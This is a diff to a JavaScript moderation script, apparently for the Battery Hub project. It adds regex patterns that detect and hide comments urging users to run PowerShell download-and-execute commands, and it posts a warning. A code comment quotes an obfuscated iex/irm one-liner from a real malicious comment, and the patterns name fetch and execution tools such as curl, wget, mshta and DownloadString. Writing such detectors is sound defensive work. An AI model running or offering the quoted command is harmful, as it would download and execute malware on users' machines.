@@ -283,9 +283,13 @@ const FETCH = /\b(irm|iwr|invoke-restmethod|invoke-webrequest|curl(\.exe)?|wget|
 const RUN = /(\biex\b|\binvoke-expression\b|\bstart-process\b|\|\s*(sh|bash|cmd)\b|-urlcache|&\s*\(|\.(exe|ps1|bat|cmd|scr|msi)\b)/i;
 const ENCODED = /\bpowershell(\.exe)?\b[^\n]{0,120}\s-(e|ec|enc|encodedcommand)\s+[a-z0-9+\/=]{20,}/i;
 const MSHTA = /\bmshta(\.exe)?\s+["']?https?:/i;
+// PowerShell that downloads and runs at once with the address hidden, so no URL shows, such as
+// iex (irm ("wi{0}sys.s{1}s" -f "n","b")) on issue #438: a download command and Invoke-Expression together.
+const PS_DOWNLOAD = /\b(irm|iwr|invoke-restmethod|invoke-webrequest|downloadstring|downloadfile|net\.webclient|start-bitstransfer)\b/i;
+const PS_RUN = /\b(iex|invoke-expression)\b/i;
 function isMalwareComment(body) {
   const text = String(body || '');
-  return (FETCH.test(text) && RUN.test(text)) || ENCODED.test(text) || MSHTA.test(text);
+  return (FETCH.test(text) && RUN.test(text)) || (PS_DOWNLOAD.test(text) && PS_RUN.test(text)) || ENCODED.test(text) || MSHTA.test(text);
 }
 const MALWARE_NOTE = "⚠️ A comment here was hidden: it asked you to run a command that downloads a program from the internet. That is malware, not a fix. Battery Hub never asks you to run commands. If you ran it, disconnect from the internet and run a full antivirus scan.";
 
